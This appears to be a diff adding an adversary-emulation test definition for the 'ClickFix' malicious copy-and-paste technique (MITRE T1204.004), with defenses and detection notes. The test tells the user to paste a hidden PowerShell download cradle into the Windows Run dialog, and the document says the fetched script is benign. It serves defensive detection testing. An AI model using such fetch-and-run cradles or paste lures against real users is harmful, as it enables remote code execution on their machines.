@@ -1,0 +1,60 @@
+attack_technique: T1204.004
+display_name: 'User Execution: Malicious Copy and Paste'
+tactics:
+  - execution
+description: Adversaries trick users into pasting commands into the Run dialog, a terminal or PowerShell (fake CAPTCHAs,
+  'fix' instructions), so the user runs the payload themselves.
+defenses:
+  - Disabling the Run dialog or PowerShell for users who do not need them.
+  - Alerting on explorer.exe starting interpreters with download cradles.
+  - User awareness of ClickFix lures.
+tests:
+  - id: f507d65b-7221-4249-95e2-503164f8e025
+    name: Download cradle pasted into the Run dialog (ClickFix)
+    description: Guides you through pasting a PowerShell download cradle into the Windows Run dialog, the 'ClickFix'
+      lure where a fake CAPTCHA or error page tells the user to press Win+R and paste.
+    source:
+      type: art
+      art_guid: cec8ad4e-0320-4984-a1ae-70ee398c9519
+      art_name: Malicious Copy and Paste through Run.exe
+      changes: Guided, since the technique is a person pasting; the pasted text starts powershell.exe (ART's paste
+        begins with 'iex', which the Run dialog cannot execute); the script URL is pinned to ART's commit (ART fetches
+        master); the script only prints Hello World and waits 33 seconds; the Run dialog records the command in RunMRU,
+        which is the artefact to look for.
+    platforms:
+      - windows
+    privilege: user
+    prevalence: very-common
+    safety:
+      risk: low
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      script_url:
+        description: Script the cradle downloads.
+        type: url
+        default: https://raw.githubusercontent.com/redcanaryco/atomic-red-team/a0e3f9bc69fed2fd711bd1f1aa87a40c33482fe6/atomics/T1204.004/src/evil.ps1
+    execute:
+      shell: manual
+      command: |-
+        As a normal user on an interactive desktop:
+        1. Press Win+R to open the Run dialog.
+        2. Paste this and press Enter:
+           powershell.exe -NoProfile -WindowStyle Hidden -Command "iex ((New-Object System.Net.WebClient).DownloadString('#{script_url}'))"
+        3. A hidden PowerShell prints Hello World and exits after 33 seconds. Check your telemetry for explorer.exe starting powershell.exe with a download cradle and for the new HKCU\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU entry.
+        Press Enter when done, b if it was blocked, or s to skip.
+    success_criteria: explorer.exe starts powershell.exe with the download cradle (or it is blocked), and RunMRU records
+      the command.
+    cleanup:
+      shell: powershell
+      command: Write-Output "Nothing to clean up"
+    analyst_notes:
+      triage: explorer.exe launching powershell, mshta, curl or cmd with download cradles, especially right after
+        browser activity, and new RunMRU values containing iex, iwr, mshta or URLs.
+      false_positives: Users rarely run download cradles from the Run dialog; this pattern is almost always a ClickFix
+        lure.
+    references:
+      - https://attack.mitre.org/techniques/T1204/004/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1204.004/T1204.004.yaml
